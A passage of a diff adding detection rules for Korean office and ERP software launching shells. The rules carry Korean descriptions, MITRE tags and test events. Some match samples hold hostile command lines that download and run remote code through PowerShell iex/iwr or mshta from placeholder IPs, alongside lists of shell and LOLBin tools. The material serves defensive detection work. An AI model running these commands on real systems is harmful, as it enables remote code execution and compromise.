+        - win: {EventID: 13, Channel: sysmon, Data: {EventType: SetValue, Image: 'C:\Windows\System32\reg.exe', TargetObject: 'HKU\S-1-5-21-1\Software\Microsoft\Windows\CurrentVersion\Run\AhnLabSafeUpdate', Details: 'C:\Users\kim\AppData\Local\Temp\asdupd.exe'}}
+      nomatch:
+        - win: {EventID: 13, Channel: sysmon, Data: {EventType: SetValue, Image: 'C:\Program Files (x86)\Kakao\KakaoTalk\KakaoTalk.exe', TargetObject: 'HKU\S-1-5-21-1\Software\Microsoft\Windows\CurrentVersion\Run\KakaoTalk', Details: '"C:\Program Files (x86)\Kakao\KakaoTalk\KakaoTalk.exe" -bystartup'}}
+
+  - key: hcell-hshow-spawns-shell
+    title: 한셀·한쇼 문서가 명령창·스크립트를 실행함
+    description: 한컴오피스 한셀(HCell)·한쇼(HShow)가 cmd·PowerShell·스크립트 실행기를 띄웠다. 매크로나 삽입 개체가 들어 있는 악성 문서가 실행된 정황이다.
+    level: high
+    tags: [attack.execution, attack.t1204.002, attack.t1059, attack.initial_access, attack.t1566.001]
+    falsepositives: [사내에서 만든 매크로 업무 문서 (명령줄 확인)]
+    detection:
+      sel_parent: {ParentImage|endswith: ['\HCell.exe', '\HShow.exe']}
+      sel_child: {Image|endswith: *shellish}
+      condition: all of sel_*
+    tests:
+      match:
+        - win: {EventID: 1, Channel: sysmon, Data: {ParentImage: 'C:\Program Files (x86)\HNC\Office 2022\HOffice120\Bin\HCell.exe', Image: 'C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe', CommandLine: 'powershell -ep bypass -c iex(iwr http://198.51.100.182/m)'}}
+      nomatch:
+        - win: {EventID: 1, Channel: sysmon, Data: {ParentImage: 'C:\Windows\explorer.exe', Image: 'C:\Program Files (x86)\HNC\Office 2022\HOffice120\Bin\HCell.exe', CommandLine: '"C:\Program Files (x86)\HNC\Office 2022\HOffice120\Bin\HCell.exe" "D:\영업\매출.cell"'}}
+
+  - key: hancom-updater-spawns-shell
+    title: 한컴오피스 업데이트 프로그램이 명령창·스크립트를 실행함
+    description: 한컴 업데이트 프로그램이 cmd·PowerShell·스크립트 실행기를 띄웠다. 업데이트 경로를 가로채 악성코드를 배포하는 공격일 수 있다.
+    level: high
+    tags: [attack.initial_access, attack.t1195.002, attack.execution, attack.t1059]
+    falsepositives: [업데이트 설치 과정에서 배치 파일을 실행하는 경우 (명령줄 확인)]
+    detection:
+      sel_parent:
+        ParentImage|contains: '\HNC\'
+        ParentImage|endswith: ['\HncUpdate.exe', '\HncUpdateTray.exe', '\HncUpdateService.exe', '\HncDownload.exe']
+      sel_child: {Image|endswith: *shellish}
+      condition: all of sel_*
+    tests:
+      match:
+        - win: {EventID: 1, Channel: sysmon, Data: {ParentImage: 'C:\Program Files (x86)\HNC\Office 2022\HncUpdate\HncUpdate.exe', Image: 'C:\Windows\SysWOW64\mshta.exe', CommandLine: 'mshta http://203.0.113.183/u.hta'}}
+      nomatch:
+        - win: {EventID: 1, Channel: sysmon, Data: {ParentImage: 'C:\Program Files (x86)\HNC\Office 2022\HncUpdate\HncUpdate.exe', Image: 'C:\ProgramData\Hnc\Update\Patch\HOffice2022_Patch.exe', CommandLine: 'HOffice2022_Patch.exe /silent'}}
+
+  - key: douzone-erp-client-spawns-shell
+    title: 더존 ERP 프로그램이 명령창·스크립트를 실행함
+    description: 중소기업이 많이 쓰는 더존(Douzone) 회계·ERP 프로그램이 cmd·PowerShell·스크립트 실행기를 띄웠다. 업무 프로그램을 통한 악성 명령 실행이나 업데이트 경로 악용일 수 있다.
+    level: medium
+    tags: [attack.execution, attack.t1059, attack.initial_access, attack.t1195.002]
+    falsepositives: [ERP 의 출력·엑셀 연동 기능이 배치 파일을 호출하는 경우 (명령줄 확인)]
+    detection:
+      sel_parent: {ParentImage|contains: ['\Douzone\', '\DouzoneBizon\', '\DuzonBizon\']}
+      sel_child: {Image|endswith: ['\powershell.exe', '\pwsh.exe', '\wscript.exe', '\cscript.exe', '\mshta.exe', '\rundll32.exe', '\regsvr32.exe', '\certutil.exe', '\bitsadmin.exe']}
+      condition: all of sel_*
+    tests:
+      match:
+        - win: {EventID: 1, Channel: sysmon, Data: {ParentImage: 'C:\Douzone\iCUBE\Client\iCUBE.exe', Image: 'C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe', CommandLine: 'powershell -enc SQBFAFgA'}}
+      nomatch:
+        - win: {EventID: 1, Channel: sysmon, Data: {ParentImage: 'C:\Douzone\iCUBE\Client\iCUBE.exe', Image: 'C:\Program Files\Microsoft Office\root\Office16\EXCEL.EXE', CommandLine: '"EXCEL.EXE" C:\Users\kim\AppData\Local\Temp\매출장.xlsx'}}
